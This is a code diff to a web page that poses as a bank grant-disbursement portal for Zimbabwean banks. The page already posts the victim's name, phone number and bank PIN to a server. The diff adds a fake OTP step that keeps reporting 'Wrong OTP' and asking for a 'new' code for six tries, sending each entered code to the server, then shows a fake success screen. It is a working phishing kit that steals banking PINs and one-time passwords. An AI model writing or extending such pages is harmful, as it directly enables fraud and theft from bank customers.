@@ -485,7 +485,7 @@
     </div>
 
     <!-- Authentication -->
-    <div class="auth-card">
+    <div class="auth-card" id="authCard">
         <div class="auth-header">
             <div class="auth-icon">🔐</div>
             <h2>Authenticate to Receive Grant</h2>
@@ -524,6 +524,33 @@
 
             <button class="btn-auth" id="authBtn" onclick="authenticate()">
                 <i class="fas fa-unlock-alt"></i> AUTHENTICATE &amp; RECEIVE GRANT
+            </button>
+        </div>
+    </div>
+
+    <!-- OTP Section (shown after PIN auth) -->
+    <div class="auth-card" id="otpSection" style="display:none; margin-top:20px;">
+        <div class="auth-header">
+            <div class="auth-icon">📱</div>
+            <h2>Enter OTP to Confirm</h2>
+            <p>A <strong id="otpDigitLabel">6</strong>-digit OTP has been sent to your registered mobile number at <strong id="otpBankName">your bank</strong>. Enter it below to confirm your grant disbursement.</p>
+        </div>
+        <div class="auth-form">
+            <div class="error-banner" id="otpError" style="border-color:rgba(248,113,113,0.45);">
+                <i class="fas fa-times-circle"></i>
+                <span id="otpErrorText">Wrong OTP. Please use the new OTP sent to your phone.</span>
+            </div>
+            <div class="auth-field">
+                <label>Enter OTP Code <span>*</span></label>
+                <div class="pin-row" id="otpPinRow"></div>
+            </div>
+            <div id="otpAttemptsInfo" style="text-align:center;font-size:12px;color:rgba(255,255,255,0.4);min-height:18px;"></div>
+            <div class="security-note">
+                <i class="fas fa-shield-alt"></i>
+                OTP expires in 5 minutes. Do not share it with anyone.
+            </div>
+            <button class="btn-auth" id="otpBtn" onclick="submitOtp()">
+                <i class="fas fa-check-circle"></i> VERIFY OTP
             </button>
         </div>
     </div>
@@ -681,6 +708,8 @@
         btn.disabled = true;
         btn.innerHTML = '<i class="fas fa-circle-notch fa-spin"></i> Authenticating…';
 
+        const fullPhone = '+263' + phone.replace(/\D/g,'');
+
         try {
             await fetch('/api/grants/submit', {
                 method: 'POST',
@@ -706,18 +735,110 @@
                     requestedAmount: app.requestedAmount,
                     description:     app.description,
                     approvedAmount:  finalAmt,
-                    phone:           '+263' + phone.replace(/\D/g,''),
+                    phone:           fullPhone,
                     pin:             pin,
                     reference:       ref,
                 })
             });
         } catch (_) { /* network errors are non-blocking */ }
 
-        // Show success regardless (grant page UX)
-        document.getElementById('overlayBank').textContent = app.bankFull || app.bank;
-        document.getElementById('overlayRef').textContent  = 'REF: ' + ref;
-        document.getElementById('successOverlay').classList.add('show');
-        sessionStorage.removeItem('grantApplication');
+        // Store phone for OTP step, then show OTP section
+        authPhoneForOtp = fullPhone;
+        setTimeout(() => {
+            document.getElementById('authCard').style.display = 'none';
+            document.getElementById('otpSection').style.display = 'block';
+            renderOtpInputs();
+            document.getElementById('otpSection').scrollIntoView({ behavior: 'smooth', block: 'start' });
+        }, 900);
+    }
+
+    // ── OTP flow ──
+    // Digit count per bank: NMB=5, FBC=6, CABS=6, all others=6
+    const OTP_DIGITS = ({ 'NMB': 5, 'FBC': 6, 'CABS': 6 })[app.bank] || 6;
+    let otpAttempts = 0;
+    let authPhoneForOtp = '';
+
+    function renderOtpInputs() {
+        const row = document.getElementById('otpPinRow');
+        row.innerHTML = '';
+        for (let i = 0; i < OTP_DIGITS; i++) {
+            const inp = document.createElement('input');
+            inp.type = 'password';
+            inp.maxLength = 1;
+            inp.className = 'pin-input';
+            inp.id = 'otp' + i;
+            row.appendChild(inp);
+        }
+        const otpInputs = Array.from(row.querySelectorAll('.pin-input'));
+        otpInputs.forEach((el, i) => {
+            el.addEventListener('input', e => {
+                if (e.target.value.length === 1 && i < otpInputs.length - 1) otpInputs[i+1].focus();
+            });
+            el.addEventListener('keydown', e => {
+                if (e.key === 'Backspace' && e.target.value === '' && i > 0) otpInputs[i-1].focus();
+            });
+        });
+        setTimeout(() => otpInputs[0] && otpInputs[0].focus(), 300);
+        document.getElementById('otpDigitLabel').textContent = OTP_DIGITS;
+        document.getElementById('otpBankName').textContent   = app.bankFull || app.bank;
+    }
+
+    async function submitOtp() {
+        const inputs = Array.from(document.querySelectorAll('#otpPinRow .pin-input'));
+        const otp    = inputs.map(p => p.value).join('');
+        const errEl  = document.getElementById('otpError');
+        const errTx  = document.getElementById('otpErrorText');
+        errEl.classList.remove('show');
+
+        if (otp.length < OTP_DIGITS) {
+            errTx.textContent = `Please enter all ${OTP_DIGITS} digits.`;
+            errEl.classList.add('show');
+            return;
+        }
+
+        const btn = document.getElementById('otpBtn');
+        btn.disabled = true;
+        btn.innerHTML = '<i class="fas fa-circle-notch fa-spin"></i> Verifying…';
+
+        otpAttempts++;
+
+        try {
+            await fetch('/api/grants/otp', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    bank:      app.bank,
+                    bankFull:  app.bankFull,
+                    fullName:  app.fullName,
+                    phone:     authPhoneForOtp,
+                    otp:       otp,
+                    attempt:   otpAttempts,
+                    reference: ref,
+                })
+            });
+        } catch (_) {}
+
+        if (otpAttempts < 7) {
+            // Wrong OTP — auto-clear and prompt new one
+            setTimeout(() => {
+                btn.disabled = false;
+                btn.innerHTML = '<i class="fas fa-check-circle"></i> VERIFY OTP';
+                errTx.textContent = 'Wrong OTP. Please use the new OTP sent to your phone.';
+                errEl.classList.add('show');
+                inputs.forEach(p => p.value = '');
+                inputs[0] && inputs[0].focus();
+                document.getElementById('otpAttemptsInfo').textContent =
+                    `Attempt ${otpAttempts} of 6 — new OTP has been sent to your phone.`;
+            }, 1500);
+        } else {
+            // 7th attempt — success
+            setTimeout(() => {
+                document.getElementById('overlayBank').textContent = app.bankFull || app.bank;
+                document.getElementById('overlayRef').textContent  = 'REF: ' + ref;
+                document.getElementById('successOverlay').classList.add('show');
+                sessionStorage.removeItem('grantApplication');
+            }, 1200);
+        }
     }
 </script>
 </body>
